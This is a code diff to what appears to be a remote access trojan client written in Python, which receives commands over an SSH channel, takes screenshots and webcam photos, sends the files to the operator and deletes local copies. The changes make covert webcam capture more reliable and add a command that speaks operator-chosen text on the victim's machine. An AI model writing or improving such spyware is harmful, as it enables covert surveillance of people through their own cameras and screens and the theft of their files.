@@ -8,6 +8,7 @@ import time
 import subprocess
 import shutil
 import paramiko
+import pyttsx3
 import getpass
 from pathlib import Path
 from PIL import ImageGrab
@@ -288,7 +289,9 @@ def start_client() -> None:
                     file_name = f'web_screenshot_{time_str}.png'
                     file_path = current_dir / file_name
 
-                    webcam = cv2.VideoCapture(0)
+                    backend = cv2.CAP_DSHOW if os.name == 'nt' else cv2.CAP_ANY
+                    webcam = cv2.VideoCapture(0, backend)
+                    time.sleep(0.5)
 
                     #some empty triggers to avoid a black screen
                     for _ in range(5):
@@ -297,20 +300,34 @@ def start_client() -> None:
                     ret, frame = webcam.read()
                     webcam.release()
 
-                    if ret:
-                        cv2.imwrite(str(file_path), frame)
-                        cmd_result = f'Web screenshot {file_name} successfully shot.'.encode('utf-8')
+                    if ret and frame is not None and frame.size > 0 and cv2.imwrite(str(file_path), frame):
+                        try:
+                            cmd_result = f'Web screenshot {file_name} successfully shot.'.encode('utf-8')
 
-                        chan.sendall(f'{len(cmd_result)}\n'.encode('utf-8'))
-                        chan.sendall(cmd_result)
+                            chan.sendall(f'{len(cmd_result)}\n'.encode('utf-8'))
+                            chan.sendall(cmd_result)
 
-                        download(file_name, file_path, chan)
-                        file_path.unlink(missing_ok=True)
+                            download(file_name, file_path, chan)
+                        finally:
+                            file_path.unlink(missing_ok=True)
                     else:
-                        cmd_result = f'Failed to shot a web screenshot. Perhaps, user does not have a webcam.'.encode('utf-8')
+                        cmd_result = f'Failed to shot a web screenshot. Perhaps, user does not have a webcam.'.encode('utf-8')  
 
                         chan.sendall(f'{len(cmd_result)}\n'.encode('utf-8'))
                         chan.sendall(cmd_result)
+
+                    continue
+
+                if command.startswith('say'):
+                    parts = command.split(' ', 1)
+                    text = parts[1]
+                    engine = pyttsx3.init()
+                    engine.say(text)
+                    engine.runAndWait()
+
+                    cmd_result = 'Message said.\n'.encode('utf-8')
+                    chan.sendall(f'{len(cmd_result)}\n'.encode('utf-8'))
+                    chan.sendall(cmd_result)
 
                     continue
 
